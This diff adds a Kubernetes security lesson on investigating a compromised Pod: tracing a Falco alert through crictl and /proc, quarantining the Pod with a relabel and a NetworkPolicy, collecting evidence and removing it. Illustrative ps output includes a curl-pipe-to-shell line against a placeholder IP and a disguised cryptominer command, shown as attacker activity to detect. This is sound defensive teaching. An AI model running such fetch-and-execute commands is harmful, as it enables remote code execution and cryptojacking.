@@ -1,0 +1,427 @@
+---
+id: cks-investigating-a-compromised-workload
+section: runtime-security
+title: "Investigating a compromised workload"
+summary: "From a Falco alert to the exact Pod and process with crictl and /proc, then the response in the right order: isolate the Pod without losing it, collect evidence, keep the healthy replicas serving, and only then remove it."
+minutes: 16
+competencies:
+  - cks/monitoring-logging-runtime-security/investigate-identify-phases-attack-bad
+  - cks/monitoring-logging-runtime-security/perform-behavioral-analytics-detect-malicious
+  - cks/monitoring-logging-runtime-security/detect-threats-physical-infrastructure-apps
+docs:
+  - title: "Kubernetes docs: Debugging Kubernetes nodes with crictl"
+    url: https://kubernetes.io/docs/tasks/debug/debug-cluster/crictl/
+  - title: "Kubernetes docs: Debug Running Pods"
+    url: https://kubernetes.io/docs/tasks/debug/debug-application/debug-running-pod/
+  - title: "Kubernetes docs: Network Policies"
+    url: https://kubernetes.io/docs/concepts/services-networking/network-policies/
+diagrams:
+  trace:
+    title: "From an alert to a process"
+    caption: "The alert carries a container ID. On the node, crictl turns it into a container, a Pod and a process ID, and /proc shows what that process really is: its binary, command line, working directory and open files."
+    nodes:
+      - { id: alert, label: "Falco alert", sub: "container_id, pod, namespace", icon: file, col: 0, row: 0, tone: warning }
+      - { id: ctr, label: "Container", sub: "crictl ps, crictl inspect", icon: container, col: 1, row: 0, tone: primary }
+      - { id: pid, label: "Process ID", sub: "info.pid on the node", icon: process, col: 2, row: 0 }
+      - { id: proc, label: "/proc/PID", sub: "exe, cmdline, cwd, fd, root", icon: file, col: 2, row: 1, tone: success }
+      - { id: pod, label: "Pod and owner", sub: "kubectl, ownerReferences", icon: pod, col: 1, row: 1 }
+    edges:
+      - { from: alert, to: ctr }
+      - { from: ctr, to: pid }
+      - { from: pid, to: proc }
+      - { from: ctr, to: pod }
+  respond:
+    title: "Isolate, collect, then remove"
+    caption: "Changing the Pod's labels takes it out of the Service and its ReplicaSet, which starts a clean replacement. A network policy cuts the isolated Pod off. It stays available for evidence until you delete it."
+    nodes:
+      - { id: bad, label: "Compromised Pod", sub: "one replica of web", icon: pod, col: 0, row: 0, tone: warning }
+      - { id: relabel, label: "Relabel", sub: "app- quarantine=true", icon: config, col: 1, row: 0, tone: primary }
+      - { id: deny, label: "Quarantine policy", sub: "no ingress, no egress", icon: policy, col: 2, row: 0, tone: primary }
+      - { id: evidence, label: "Collect evidence", sub: "spec, logs, files, capture", icon: file, col: 2, row: 1 }
+      - { id: remove, label: "Remove", sub: "delete the Pod, fix the cause", icon: policy, col: 1, row: 1, tone: success }
+      - { id: healthy, label: "Healthy replicas", sub: "still behind the Service", icon: service, col: 0, row: 1, tone: success }
+    edges:
+      - { from: bad, to: relabel }
+      - { from: relabel, to: deny }
+      - { from: deny, to: evidence }
+      - { from: evidence, to: remove }
+video:
+  voice: af_heart
+  speed: 1
+  scenes:
+    - id: intro
+      title: "An alert is the beginning"
+      narration: >-
+        An alert says that something happened. Now you need to know what, where and how far it went. And you
+        need to stop it without destroying the traces.
+      visual:
+        kind: title
+        heading: "Investigating a compromised workload"
+        subheading: "Identify, isolate, collect, remove"
+    - id: trace
+      title: "From alert to process"
+      narration: >-
+        The alert carries a container I D. On the node, the runtime tool shows the container behind it. Its
+        details hold the process I D. The proc file system shows what that process really is. And the same
+        container leads to the Pod and its owner.
+      visual:
+        kind: diagram
+        diagram: trace
+        steps:
+          - [alert]
+          - [ctr, alert-ctr]
+          - [pid, ctr-pid]
+          - [proc, pid-proc]
+          - [pod, ctr-pod]
+    - id: proc
+      title: "What /proc tells you"
+      narration: >-
+        The exe link names the binary that runs. The command line shows its arguments. The working directory
+        shows where it was started. And the root link opens the container's file system from the node.
+      visual:
+        kind: points
+        heading: "/proc/PID"
+        items:
+          - "exe: the binary, even if deleted"
+          - "cmdline: arguments"
+          - "cwd: working directory"
+          - "root: the container's files"
+    - id: respond
+      title: "Isolate, collect, remove"
+      narration: >-
+        One replica is compromised. Change its labels, and the Service and the ReplicaSet let go of it. A policy
+        cuts its network. Collect the evidence while it still runs. Then delete it and fix the cause. The
+        healthy replicas served traffic the whole time.
+      visual:
+        kind: diagram
+        diagram: respond
+        steps:
+          - [bad]
+          - [relabel, bad-relabel]
+          - [deny, relabel-deny]
+          - [evidence, deny-evidence]
+          - [remove, evidence-remove]
+          - [healthy]
+    - id: recap
+      title: "Recap"
+      narration: >-
+        Identify the exact container before you act. Isolate before you delete. Collect what disappears first.
+        And remove only the compromised Pod, unless the whole workload is bad.
+      visual:
+        kind: points
+        heading: "Remember"
+        items:
+          - "container_id, crictl, /proc"
+          - "Relabel and quarantine"
+          - "Evidence before deletion"
+          - "Keep healthy replicas serving"
+---
+
+## Why order matters
+
+The reflex after an alert is `kubectl delete pod`. It stops the behaviour, and it destroys almost everything
+you could have learned: the processes, the files the attacker dropped into the container's writable layer,
+the memory, the open connections. A new Pod from the same Deployment starts seconds later with the same
+weakness, and nobody knows how the attacker got in.
+
+The opposite mistake is to investigate at length while the workload keeps serving customers and the attacker
+keeps working. A good response does both in the right order: **identify** the exact workload, **isolate** it
+so that it can do no more harm, **collect** what will be needed, then **remove** it and fix the cause. Tasks
+ask for pieces of this: "find the Pod that does X and write its name to a file", "stop the offending Pod but
+keep the Deployment's other replicas running", "save the alert lines".
+
+<KeyIdea>
+Work from the alert inwards and act from the outside in. The alert's `container_id` leads, through `crictl`
+on the node, to the container, its Pod and its process ID, and `/proc/<pid>` shows what really runs. Then
+**isolate** (take the Pod out of its Service and controller, cut its network), **collect** (spec, logs,
+processes, files), and only then **remove**. Touch only what is compromised: healthy replicas keep serving.
+</KeyIdea>
+
+## What you have to work with
+
+<Diagram id="trace" />
+
+| Source | Where | Tells you |
+|---|---|---|
+| Falco alert | journal or file on the node | rule, time, command, `container_id`, Pod, namespace |
+| `crictl ps`, `crictl inspect`, `crictl pods` | node | container name, image, Pod, process ID, mounts |
+| `/proc/<pid>/` | node | binary, arguments, working directory, environment, open files |
+| `kubectl get pod -o yaml`, `describe`, `logs` | API | spec, owner, ServiceAccount, node, restarts, output |
+| `kubectl get events` | API | recent changes around the Pod |
+| Audit log | control plane | who created or changed the workload |
+| Sysdig | node | everything the container does from now on |
+
+### From the alert to the container
+
+A Falco alert ends with fields such as `container_id=5c0d7e19ab42 container_name=web k8s_pod_name=web-6b7f9c8d5-x2x7p
+k8s_ns_name=shop`. If the Pod fields are there, you have your answer. The container ID is still worth using: a
+Pod can have several containers, and the ID names exactly one.
+
+```bash
+# on node01
+sudo crictl ps --id 5c0d7e19ab42
+sudo crictl inspect -o go-template --template '{{.info.pid}}' 5c0d7e19ab42
+sudo crictl inspect 5c0d7e19ab42 | grep -E '"io.kubernetes.pod.(name|namespace)"'
+```
+
+`crictl` accepts the shortened ID, and `crictl ps` already names the Pod in its last column. `.info.pid` is
+the process ID of the container's first process **as the node sees it**. The nodes have no `jq`, so the
+examples use `crictl`'s own template output and `grep`.
+
+### What /proc shows
+
+Every process on the node, in a container or not, has a directory `/proc/<pid>`:
+
+| Entry | Content |
+|---|---|
+| `exe` | link to the binary that runs; shows `(deleted)` if the file was removed after start |
+| `cmdline` | arguments, separated by NUL bytes (`tr '\0' ' '` makes them readable) |
+| `cwd` | link to the working directory |
+| `environ` | environment variables at start, NUL separated |
+| `fd/` | open files and sockets |
+| `status` | name, parent PID (`PPid`), user IDs, capabilities (`CapEff`) |
+| `root` | the root directory **as the process sees it**: the container's file system |
+
+`root` is the valuable one: `sudo ls /proc/<pid>/root/tmp` lists the container's `/tmp` from the node, without
+running anything inside the container and without needing a shell or `ls` in its image.
+
+The container's first process is rarely the interesting one. The shell or miner the attacker started is a
+child, with its own PID. Find it by name, or list everything in the container's PID namespace:
+
+```bash
+# on node01
+sudo crictl exec 5c0d7e19ab42 ps -ef            # if the image has ps
+ps -o pid,ppid,user,args --ppid "$(sudo crictl inspect -o go-template --template '{{.info.pid}}' 5c0d7e19ab42)"
+```
+
+### Which phase is it?
+
+Name what you see, with the phases from
+[Attack phases and behavioural analytics](/certs/cks/lessons/cks-attack-phases-and-behavioural-analytics):
+
+| Observation | Phase |
+|---|---|
+| a shell as child of the application process | execution, after initial access through the application |
+| a binary in `/tmp` or `/dev/shm` that the image does not contain | execution, tool download |
+| reads of the ServiceAccount token, calls to the API server | discovery, credential access |
+| a new CronJob, DaemonSet or changed image | persistence |
+| a miner at full CPU, outbound connections to a pool | impact |
+
+The phase tells you where to look next. A miner alone is an incident in one Pod; token reads followed by API
+requests mean the audit log must be checked for what that ServiceAccount did.
+
+<Callout kind="warning" title="Do exactly what the task says">
+"Delete the Pod", "scale the Deployment to zero" and "isolate the Pod" are different instructions with
+different checks. If a task says delete, do not quarantine instead. The full procedure in this lesson is what
+you do when the choice is yours; in a task, the wording decides.
+</Callout>
+
+<DeepDive title="What is lost when, and tools for images without a shell">
+Evidence disappears in an order. Process memory and network connections go when the process ends. The
+container's **writable layer**, with every file written outside a volume, goes when the container is removed:
+on a container restart inside the same Pod already, and for good when the Pod is deleted. `emptyDir` volumes
+go with the Pod. Container logs survive a restart once (`kubectl logs --previous`) and are deleted with the
+Pod. The API object is gone on deletion; the audit log and Falco's alerts remain. So collect in that order:
+processes and connections first, files next, API objects last.
+
+To freeze a process without ending it, `sudo kill -STOP <pid>` on the node stops it from running while its
+memory and files stay; `kill -CONT` resumes it. A stopped main process fails its liveness probe if it has
+one, and the kubelet then restarts the container, so this is for minutes, not hours.
+
+For an image without a shell, two ways in:
+
+- from the node, `/proc/<pid>/root/` as above, and `sudo nsenter -t <pid> -n ss -tnp` to run the **node's**
+  `ss` inside the container's network namespace;
+- from the API, an ephemeral container that shares the target's process namespace:
+  `kubectl -n shop debug -it web-6b7f9c8d5-x2x7p --image=busybox:1.37 --target=web -- sh`. It changes the Pod
+  object, so note that you did it.
+
+Avoid `kubectl exec` into a compromised container for more than a quick look: you run the attacker's
+binaries, possibly a replaced `ls` or `ps`. The view from the node is the trustworthy one.
+
+Finally, if the alert came from a **privileged** Pod, a hostPath mount or the node itself, the node is in
+scope: `kubectl cordon node01` keeps new Pods away while you look, and the clean end is to rebuild the node,
+not to tidy it.
+</DeepDive>
+
+## How to respond
+
+<Diagram id="respond" />
+
+1. **Identify**: container, Pod, namespace, node, owner, ServiceAccount. Write down the alert lines.
+2. **Isolate without deleting**:
+   - change the Pod's labels so that the Service's selector and the ReplicaSet's selector no longer match.
+     The Service stops sending traffic to it, and the ReplicaSet starts a **clean replacement**;
+   - apply a NetworkPolicy that selects the new label and allows nothing in or out.
+3. **Collect**: Pod YAML, description, logs, process list, suspicious files, optionally a Sysdig capture.
+4. **Remove**: delete the isolated Pod.
+5. **Fix the cause**, or the replacement is next: patch the image, close the hole, rotate the credentials the
+   Pod could read (its ServiceAccount token, mounted Secrets), enforce the policy that would have prevented
+   it.
+
+If **all** replicas show the behaviour, the image or the manifest is the problem: scale the Deployment to
+zero (or delete it, as told) after saving its YAML.
+
+## Using it
+
+<Example title="From the alert to Pod, process and binary">
+```bash
+# on node01
+sudo journalctl -u falco-modern-bpf --no-pager --since "15 minutes ago" | grep -o 'container_id=[^ ]*' | sort | uniq -c
+#      41 container_id=5c0d7e19ab42
+
+sudo crictl inspect -o go-template --template '{{.info.pid}}' 5c0d7e19ab42
+# 48011
+sudo crictl inspect 5c0d7e19ab42 | grep -E '"io.kubernetes.pod.(name|namespace)"'
+#       "io.kubernetes.pod.name": "web-6b7f9c8d5-x2x7p",
+#       "io.kubernetes.pod.namespace": "shop",
+
+ps -o pid,ppid,user,args --ppid 48011
+#   PID  PPID USER  ARGS
+# 51877 48011 101   sh -c curl -s http://203.0.113.50/x | sh
+# 51902 51877 101   /tmp/.cache/kworker -o pool.example:3333
+
+sudo ls -l /proc/51902/exe /proc/51902/cwd
+# /proc/51902/exe -> /tmp/.cache/kworker
+# /proc/51902/cwd -> /tmp/.cache
+sudo cat /proc/51902/cmdline | tr '\0' ' '; echo
+sudo ls -la /proc/51902/root/tmp/.cache/
+```
+
+One container produces the alerts. Its main process (48011) has a shell as child, which downloaded and started
+a program from `/tmp/.cache` that pretends to be a kernel thread. PIDs, names and addresses are illustrative.
+</Example>
+
+<Example title="Take the Pod out of service, keep the replicas">
+```bash
+kubectl -n shop get pods -l app=web -o wide
+# NAME                  READY  STATUS   NODE
+# web-6b7f9c8d5-x2x7p   1/1    Running  node01
+# web-6b7f9c8d5-k8m2d   1/1    Running  node02
+# web-6b7f9c8d5-p4wz9   1/1    Running  node02
+
+kubectl -n shop label pod web-6b7f9c8d5-x2x7p app- quarantine=true
+kubectl -n shop get pods -L app,quarantine
+# NAME                  READY  STATUS   APP  QUARANTINE
+# web-6b7f9c8d5-x2x7p   1/1    Running       true
+# web-6b7f9c8d5-k8m2d   1/1    Running  web
+# web-6b7f9c8d5-p4wz9   1/1    Running  web
+# web-6b7f9c8d5-t7c5n   1/1    Running  web
+kubectl -n shop get endpointslices -l kubernetes.io/service-name=web -o jsonpath='{range .items[*].endpoints[*]}{.targetRef.name}{"\n"}{end}'
+```
+
+`app-` removes the label `app`. The Pod no longer matches the ReplicaSet (which starts `t7c5n` to get back to
+three) nor the Service (whose endpoints now list only the three healthy Pods). The compromised Pod still
+runs, untouched, on its node. Check which labels the selectors use first:
+`kubectl -n shop get deploy web -o jsonpath='{.spec.selector.matchLabels}'`.
+</Example>
+
+<Example title="Cut the quarantined Pod off the network">
+```yaml
+apiVersion: networking.k8s.io/v1
+kind: NetworkPolicy
+metadata:
+  name: quarantine
+  namespace: shop
+spec:
+  podSelector:
+    matchLabels:
+      quarantine: "true"
+  policyTypes:
+  - Ingress
+  - Egress
+```
+
+```bash
+kubectl apply -f quarantine.yaml
+kubectl -n shop describe networkpolicy quarantine | grep -A3 'Allowing'
+```
+
+Both policy types are listed and no rules follow, so nothing is allowed in either direction, DNS included;
+the pattern is the one from
+[Default deny and egress policies](/certs/cks/lessons/cks-default-deny-and-egress-policies). The miner loses
+its pool and the attacker loses the shell, while the Pod stays for inspection from the node.
+</Example>
+
+<Example title="Collect the evidence">
+```bash
+mkdir -p ~/evidence
+kubectl -n shop get pod web-6b7f9c8d5-x2x7p -o yaml > ~/evidence/pod.yaml
+kubectl -n shop describe pod web-6b7f9c8d5-x2x7p > ~/evidence/describe.txt
+kubectl -n shop logs web-6b7f9c8d5-x2x7p --all-containers --timestamps > ~/evidence/logs.txt
+kubectl -n shop get events --field-selector involvedObject.name=web-6b7f9c8d5-x2x7p > ~/evidence/events.txt
+```
+
+```bash
+# on node01
+sudo mkdir -p /opt/evidence
+sudo journalctl -u falco-modern-bpf --no-pager --since "1 hour ago" | grep 5c0d7e19ab42 | sudo tee /opt/evidence/falco.log >/dev/null
+ps -e -o pid,ppid,user,lstart,args --forest | sudo tee /opt/evidence/ps.txt >/dev/null
+sudo cp -a /proc/51902/root/tmp/.cache /opt/evidence/tmp-cache
+sudo sha256sum /opt/evidence/tmp-cache/*
+sudo sysdig --modern-bpf -M 30 -w /opt/evidence/web.scap container.id=5c0d7e19ab42
+```
+
+API objects from the workstation, node-level facts on the node. The copy through `/proc/<pid>/root` takes the
+dropped files without executing anything in the container. The capture is optional, with the options from
+[Introduction to Sysdig](/certs/cks/lessons/cks-introduction-to-sysdig).
+</Example>
+
+<Example title="Remove it, and check what it could reach">
+```bash
+kubectl -n shop delete pod web-6b7f9c8d5-x2x7p
+kubectl -n shop get pods -l app=web
+kubectl -n shop get pod -l app=web -o jsonpath='{.items[0].spec.serviceAccountName}{"\n"}'
+# web
+kubectl auth can-i --list --as=system:serviceaccount:shop:web -n shop | head
+```
+
+Three healthy replicas remain. The last two commands answer "what could the attacker do with this Pod's
+identity?": if the ServiceAccount can read Secrets or create Pods, the investigation continues in the audit
+log, and those Secrets are rotated.
+</Example>
+
+## Tricks
+
+<Trick title="Count before you conclude">
+`grep -o 'container_id=[^ ]*' | sort | uniq -c` over the alerts shows at a glance whether one container is
+responsible or several. One of three replicas points to an intrusion; all three point to the image or the
+manifest.
+</Trick>
+
+<Trick title="The node's ps shows containers too">
+Container processes are ordinary processes on the node. `ps -e -o pid,ppid,args --forest` shows each container
+as a tree under its `containerd-shim`, and a shell or an odd binary under an application process stands out
+without entering any container.
+</Trick>
+
+## Common mistakes
+
+- **Deleting first**: the writable layer, the processes and the logs are gone, and the cause stays unknown.
+- **Deleting the Pod of a controller and stopping there**: the replacement has the same weakness.
+- **Scaling the whole Deployment to zero** when one replica is affected and the task says to keep the service
+  running.
+- **Relabelling with the wrong key**: the Service or the ReplicaSet still selects the Pod. Compare with the
+  selectors, then check the endpoints.
+- **A quarantine policy with only `Ingress`**: the miner and the reverse shell are egress.
+- **Reading `/proc/<pid>` of the wrong process**: `.info.pid` is the container's first process; the attacker's
+  process is usually a child.
+- **Working on the wrong node**: `crictl` and `/proc` only know the node you are on. `kubectl get pod -o wide`
+  names it.
+- **Trusting tools inside the container**: look from the node.
+- **Forgetting the identity**: the Pod's ServiceAccount token and mounted Secrets must be considered stolen.
+
+## Recap
+
+- Alert `container_id` to `crictl ps --id` and `crictl inspect` (`.info.pid`, Pod labels), then
+  `/proc/<pid>/exe`, `cmdline`, `cwd`, `root`.
+- Name the **phase**: it tells you how far to look (Pod, ServiceAccount, node).
+- **Isolate**: `kubectl label pod <name> app- quarantine=true` removes it from Service and ReplicaSet; a
+  NetworkPolicy on `quarantine=true` with both policy types and no rules cuts its network.
+- **Collect** in order of loss: processes, files in the writable layer, logs, API objects.
+- **Remove** the Pod; scale to zero only when the whole workload is bad; then fix the cause and rotate
+  credentials.
+- In a task, the exact instruction wins over the general procedure.
+
+Next, **Ensuring container immutability at runtime**: containers that cannot be changed while they run, so
+that a dropped binary has nowhere to go.
